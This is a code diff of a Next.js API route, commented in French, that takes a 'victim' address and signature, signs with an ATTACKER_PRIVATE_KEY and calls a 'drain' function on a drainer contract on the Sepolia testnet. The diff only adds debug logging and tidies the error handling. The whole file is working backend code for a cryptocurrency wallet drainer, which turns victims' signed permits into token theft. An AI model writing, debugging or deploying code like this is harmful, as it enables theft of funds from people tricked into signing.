@@ -22,32 +22,34 @@ const abi = [{
 
 export async function POST(req: NextRequest) {
   try {
-    const { victim, value, deadline, signature } = await req.json();
+    const body = await req.json();
+    const { victim, value, deadline, signature } = body;
+
+    console.log("=== BODY REÇU ===", body);
 
     const { v, r, s } = parseSignature(signature);
 
-    console.log("DEBUG signature:", {
+    console.log("=== SIGNATURE PARSÉE ===", {
       v: String(v),
-      r,
-      s,
       vType: typeof v,
+      r,
       rType: typeof r,
+      s,
       sType: typeof s,
     });
 
-    if (v === undefined || v === null) throw new Error("v manquant dans la signature");
-    if (!r || !s) throw new Error("r ou s manquant dans la signature");
+    if (v === undefined || v === null) throw new Error("v manquant");
+    if (!r || !s) throw new Error("r ou s manquant");
 
-    // Normalisation de v
     let vNum = typeof v === "bigint" ? Number(v) : v;
     if (vNum === 0 || vNum === 1) vNum += 27;
     if (vNum !== 27 && vNum !== 28) {
-      throw new Error(`v invalide: ${vNum} (attendu 27 ou 28)`);
+      throw new Error(`v invalide: ${vNum}`);
     }
 
-    // Vérification des autres paramètres
-    if (!victim || victim.length !== 42) throw new Error("victim invalide");
-    if (!value) throw new Error("value manquant");
+    if (!victim || victim.length !== 42) throw new Error(`victim invalide: ${victim}`);
+    if (!value) throw new Error(`value manquant: ${value}`);
+    if (!deadline) throw new Error(`deadline manquant: ${deadline}`);
 
     const rawKey = process.env.ATTACKER_PRIVATE_KEY?.trim();
     if (!rawKey) throw new Error("ATTACKER_PRIVATE_KEY manquante");
@@ -60,22 +62,24 @@ export async function POST(req: NextRequest) {
       transport: http("https://rpc.ankr.com/eth_sepolia"),
     });
 
-    // Simulation pour obtenir une erreur détaillée si le call revert
     const publicClient = createPublicClient({
       chain: sepolia,
       transport: http("https://rpc.ankr.com/eth_sepolia"),
     });
+
+    const args = [victim, BigInt(value), BigInt(deadline), vNum, r, s] as const;
+    console.log("=== ARGS ENVOYÉS ===", args);
 
     try {
       await publicClient.simulateContract({
         address: DRAINER_ADDRESS,
         abi,
         functionName: "drain",
-        args: [victim, BigInt(value), BigInt(deadline), vNum, r, s],
+        args,
         account,
       });
     } catch (simError: any) {
-      console.error("SIMULATION ERROR:", simError);
+      console.error("=== SIMULATION ERROR ===", simError);
       throw new Error(`Simulation échouée: ${simError?.shortMessage || simError?.message}`);
     }
 
@@ -83,12 +87,12 @@ export async function POST(req: NextRequest) {
       address: DRAINER_ADDRESS,
       abi,
       functionName: "drain",
-      args: [victim, BigInt(value), BigInt(deadline), vNum, r, s],
+      args,
     });
 
     return NextResponse.json({ success: true, txHash: hash });
   } catch (error: any) {
-    console.error("API DRAIN ERROR:", error);
+    console.error("=== API DRAIN ERROR ===", error);
     return NextResponse.json(
       { error: error?.shortMessage || error?.message || "Erreur inconnue" },
       { status: 500 }
